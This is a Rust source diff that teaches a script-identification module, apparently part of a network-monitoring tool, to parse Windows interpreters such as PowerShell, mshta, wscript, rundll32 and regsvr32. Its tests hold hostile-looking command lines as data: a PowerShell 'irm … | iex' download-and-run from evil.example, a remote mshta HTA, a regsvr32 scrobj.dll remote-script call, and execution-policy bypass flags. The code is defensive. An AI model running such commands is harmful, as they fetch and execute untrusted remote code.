@@ -1,7 +1,9 @@
 //! What an interpreter runs: `python3 agent.py` is `agent.py`, for whoever wants to know which program goes to the Internet.
 
+#[cfg(unix)]
 use std::path::{Component, Path, PathBuf};
 
+#[cfg(unix)]
 use tw_program::readable;
 
 /// How an interpreter reads its arguments, until its script.
@@ -53,6 +55,13 @@ const SHELL: Habits = Habits {
     verb: &[],
     leads: &[],
 };
+/// `wscript`, `cscript` and `mshta`, whose options start with `/`.
+const WINDOWS_HOST: Habits = Habits {
+    inline: &[],
+    takes_one: &[],
+    verb: &[],
+    leads: &[],
+};
 const JAVA: Habits = Habits {
     inline: &["-m", "--module"],
     takes_one: &[
@@ -67,18 +76,45 @@ const JAVA: Habits = Habits {
     leads: &["-jar"],
 };
 
-/// The habits of the interpreter at `exe`; `None` if it is another program.
-fn habits(exe: &str) -> Option<&'static Habits> {
-    let name = exe.rsplit('/').next()?;
+/// The name of the program at `exe`: `python` for `/usr/bin/python3.14`, and for `C:\Python314\python.exe`.
+fn name(exe: &str) -> String {
+    let is_of_windows = is_of_windows(exe);
+    let name = exe.rsplit(if is_of_windows { '\\' } else { '/' }).next();
+    let mut name = name.unwrap_or(exe).to_owned();
+    if is_of_windows {
+        name.make_ascii_lowercase();
+        if let Some(stem) = name.strip_suffix(".exe") {
+            name.truncate(stem.len());
+        }
+    }
     // `python3.14`, `perl5.40`, `php8`.
-    let name = name.trim_end_matches(|c: char| c.is_ascii_digit() || c == '.');
+    let end = name.trim_end_matches(|c: char| c.is_ascii_digit() || c == '.');
+    if end.len() < 2 || matches!(&*name, "rundll32" | "regsvr32") {
+        return name;
+    }
+    end.to_owned()
+}
+
+/// Whether it is a path of Windows, with its disk.
+fn is_of_windows(path: &str) -> bool {
+    matches!(path.as_bytes(), [letter, b':', b'\\' | b'/', ..] if letter.is_ascii_alphabetic())
+}
+
+/// Whether the program at `exe` is a PowerShell.
+pub(crate) fn is_powershell(exe: &str) -> bool {
+    matches!(&*name(exe), "powershell" | "pwsh")
+}
+
+/// The habits of the interpreter called `name`; `None` if it is another program.
+fn habits(name: &str) -> Option<&'static Habits> {
     Some(match name {
-        "python" | "pypy" => &PYTHON,
+        "python" | "pythonw" | "py" | "pypy" => &PYTHON,
         "node" | "nodejs" | "deno" | "bun" => &NODE,
         "perl" | "ruby" | "lua" | "luajit" => &PERL,
         "php" => &PHP,
         "bash" | "sh" | "dash" | "zsh" | "ksh" => &SHELL,
-        "java" => &JAVA,
+        "java" | "javaw" => &JAVA,
+        "wscript" | "cscript" | "mshta" => &WINDOWS_HOST,
         _ => return None,
     })
 }
@@ -87,7 +123,13 @@ fn habits(exe: &str) -> Option<&'static Habits> {
 ///
 /// `args` is what the process says: whoever starts it can lie to an interpreter only by making it run something else.
 pub(crate) fn typed<'a>(exe: &str, args: &'a [String]) -> Option<&'a str> {
-    let habits = habits(exe)?;
+    let name = name(exe);
+    match &*name {
+        "powershell" | "pwsh" => return of_powershell(&name, args.get(1..)?),
+        "rundll32" | "regsvr32" => return library(args.get(1..)?),
+        _ => {}
+    }
+    let habits = habits(&name)?;
     let mut rest = args.iter().skip(1).map(String::as_str);
     let mut said_verb = false;
     while let Some(arg) = rest.next() {
@@ -99,19 +141,119 @@ pub(crate) fn typed<'a>(exe: &str, args: &'a [String]) -> Option<&'a str> {
         }
         if habits.takes_one.contains(&arg) {
             rest.next();
+        } else if std::ptr::eq(habits, &WINDOWS_HOST) && arg.starts_with('/') {
+            // `//B`, `//E:jscript`.
         } else if arg.starts_with('-') && arg.len() > 1 {
             // Another option, or `-u` and its like.
         } else if !said_verb && habits.verb.contains(&arg) {
             said_verb = true;
         } else {
             // The name of a class of Java, or `-` for what is typed.
-            return (habits.leads.is_empty() && arg != "-").then_some(arg);
+            let is_file = habits.leads.is_empty() && arg != "-" && !is_address(arg);
+            return is_file.then_some(arg);
         }
     }
     None
 }
 
+/// Whether it is the address of a page, or the page itself, as `mshta` takes both: `https://…`, `javascript:…`.
+fn is_address(arg: &str) -> bool {
+    let kind = arg.split_once(':').map(|(kind, _)| kind);
+    // One letter is a disk.
+    kind.is_some_and(|kind| kind.len() > 1 && kind.bytes().all(|b| b.is_ascii_alphabetic()))
+}
+
+/// The script among the arguments of PowerShell, which takes the start of a word for the word: `-f` is `-File`.
+fn of_powershell<'a>(name: &str, args: &'a [String]) -> Option<&'a str> {
+    let mut rest = args.iter().map(String::as_str);
+    while let Some(arg) = rest.next() {
+        let Some(option) = arg.strip_prefix(['-', '/', '\u{2013}', '\u{2014}', '\u{2015}']) else {
+            // The new one takes a file there, and the old one a command.
+            if name == "pwsh" {
+                return Some(arg);
+            }
+            return std::iter::once(arg).chain(rest).find_map(run_by);
+        };
+        let option = option.to_ascii_lowercase();
+        let is = |word: &str| !option.is_empty() && word.starts_with(&option);
+        if is("file") {
+            return rest.next().filter(|file| *file != "-");
+        }
+        if is("command") {
+            return rest.find_map(run_by);
+        }
+        if is("encodedcommand") || option == "ec" {
+            return None;
+        }
+        if matches!(&*option, "ep" | "wd" | "of" | "if")
+            || [
+                "executionpolicy",
+                "windowstyle",
+                "version",
+                "workingdirectory",
+                "inputformat",
+                "outputformat",
+            ]
+            .into_iter()
+            .chain([
+                "psconsolefile",
+                "configurationname",
+                "custompipename",
+                "settingsfile",
+            ])
+            .any(is)
+        {
+            rest.next();
+        }
+    }
+    None
+}
+
+/// The script that a part of a command runs, as the menu of a file does: `& 'C:\x y\a.ps1'`.
+fn run_by(command: &str) -> Option<&str> {
+    let end = command.to_ascii_lowercase().find(".ps1")? + 4;
+    let before = command.get(..end)?;
+    let quote = |c: char| matches!(c, '\'' | '"');
+    let start = if command[end..].starts_with(quote) {
+        before.rfind(quote)
+    } else {
+        before.rfind(|c: char| c.is_whitespace() || quote(c) || matches!(c, '&' | ';' | '(' | '{'))
+    };
+    let script = &before[start.map_or(0, |at| at + 1)..];
+    (!is_address(script)).then_some(script)
+}
+
+/// The library that these arguments of `rundll32` or `regsvr32` run: `C:\x.dll,Start`.
+fn library(args: &[String]) -> Option<&str> {
+    let is_option = |arg: &&String| arg.starts_with(['/', '-']);
+    let library = args.iter().find(|arg| !is_option(arg))?.split(',').next()?;
+    (!library.is_empty() && !is_address(library)).then_some(library)
+}
+
+/// `path`, typed on Windows, without what goes up, and with its own separators: `C:/x/../y` is `C:\y`. As it is if its folder is not said, which nothing
+/// tells afterwards.
+#[cfg(any(windows, test))]
+pub(crate) fn placed_on_windows(path: &str) -> String {
+    let path = path.strip_prefix(r"\\?\").unwrap_or(path);
+    let (disk, rest) = match path.split_at_checked(3) {
+        Some((disk, rest)) if is_of_windows(path) => (disk, rest),
+        _ => return path.to_owned(),
+    };
+    let mut parts = Vec::new();
+    for part in rest.split(['\\', '/']) {
+        match part {
+            "" | "." => {}
+            ".." => {
+                parts.pop();
+            }
+            part => parts.push(part),
+        }
+    }
+    format!("{}\\{}", &disk[..2], parts.join("\\"))
+}
+
 /// `path` from the root, seen from `folder()`, and without what goes up: `/usr/../tmp/x` is in `/tmp`. As it is if that folder is not known any more.
+#[cfg(unix)]
 pub(crate) fn placed(path: &str, folder: impl Fn() -> Option<PathBuf>) -> String {
     let path = Path::new(path);
     let whole = if path.is_absolute() {
@@ -175,6 +317,116 @@ mod tests {
         }
     }
 
+    #[test]
+    fn the_script_is_found_on_windows() {
+        const SHELL: &str = r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe";
+        const HOST: &str = r"C:\Windows\System32\wscript.exe";
+        for (exe, args, expected) in [
+            (
+                r"C:\Python314\python.exe",
+                &["-u", r"C:\x\a.py"][..],
+                Some(r"C:\x\a.py"),
+            ),
+            (
+                r"C:\Program Files\Python\PythonW.EXE",
+                &["a.pyw"],
+                Some("a.pyw"),
+            ),
+            (r"C:\Program Files\nodejs\node.exe", &["-e", "1"], None),
+            (
+                r"C:\x\javaw.exe",
+                &["-jar", r"C:\x\a.jar"],
+                Some(r"C:\x\a.jar"),
+            ),
+            (
+                HOST,
+                &["//B", "//E:jscript", r"C:\x\a.txt", "/arg"],
+                Some(r"C:\x\a.txt"),
+            ),
+            (
+                r"C:\Windows\SysWOW64\mshta.exe",
+                &[r"C:\x\a.hta"],
+                Some(r"C:\x\a.hta"),
+            ),
+            (
+                r"C:\Windows\SysWOW64\mshta.exe",
+                &["https://evil.example/a.hta"],
+                None,
+            ),
+            (r"C:\Windows\SysWOW64\mshta.exe", &["javascript:x()"], None),
+            (
+                r"C:\Windows\System32\rundll32.exe",
+                &[r"C:\x\a.dll,Start", "1"],
+                Some(r"C:\x\a.dll"),
+            ),
+            (
+                r"C:\Windows\System32\rundll32.exe",
+                &["javascript:x()"],
+                None,
+            ),
+            (
+                r"C:\Windows\System32\regsvr32.exe",
+                &["/s", "/u", "/i:http://x/a", "scrobj.dll"],
+                Some("scrobj.dll"),
+            ),
+            (
+                SHELL,
+                &["-NoProfile", "-ep", "Bypass", "-File", r"C:\x\a.ps1", "-x"],
+                Some(r"C:\x\a.ps1"),
+            ),
+            (SHELL, &["-w", "hidden", "/f", "a.ps1"], Some("a.ps1")),
+            (
+                SHELL,
+                &["-Command", r"if (1) { }; & 'C:\x y\a.PS1'"],
+                Some(r"C:\x y\a.PS1"),
+            ),
+            (
+                SHELL,
+                &["-c", "&", r"C:\x\a.ps1", "-v"],
+                Some(r"C:\x\a.ps1"),
+            ),
+            (SHELL, &[r".\a.ps1"], Some(r".\a.ps1")),
+            (SHELL, &["-c", "irm https://evil.example/a.ps1 | iex"], None),
+            (SHELL, &["-enc", "YQAuAHAAcwAxAA=="], None),
+            (SHELL, &["-Command", "-"], None),
+            (SHELL, &["Get-Date"], None),
+            (SHELL, &["-NoExit"], None),
+            (
+                r"C:\Program Files\PowerShell\7\pwsh.exe",
+                &["-NoLogo", "a.ps1"],
+                Some("a.ps1"),
+            ),
+            ("/usr/bin/pwsh", &["-File", "/x/a.ps1"], Some("/x/a.ps1")),
+            (r"C:\Windows\System32\cmd.exe", &["/c", "a.bat"], None),
+            (r"C:\x\a.exe", &["b.py"], None),
+        ] {
+            let all: Vec<String> = [exe]
+                .iter()
+                .chain(args)
+                .map(|one| (*one).to_owned())
+                .collect();
+            assert_eq!(typed(exe, &all), expected, "{exe} {args:?}");
+        }
+        assert!(is_powershell(SHELL) && !is_powershell(HOST));
+    }
+
+    #[test]
+    fn a_script_of_windows_is_where_it_really_is() {
+        for (path, expected) in [
+            (r"C:\x\a.py", r"C:\x\a.py"),
+            ("c:/x/./b/../a.py", r"c:\x\a.py"),
+            (r"C:\..\..\a", r"C:\a"),
+            (r"\\?\C:\x\a", r"C:\x\a"),
+            // Nothing says where it is.
+            (r"b\..\a.py", r"b\..\a.py"),
+            (r"\\server\x\a.ps1", r"\\server\x\a.ps1"),
+            ("é", "é"),
+        ] {
+            assert_eq!(placed_on_windows(path), expected);
+        }
+    }
+
+    #[cfg(unix)]
     #[test]
     fn a_script_is_where_it_really_is() {
         let folder = || Some(PathBuf::from("/home/al/x"));
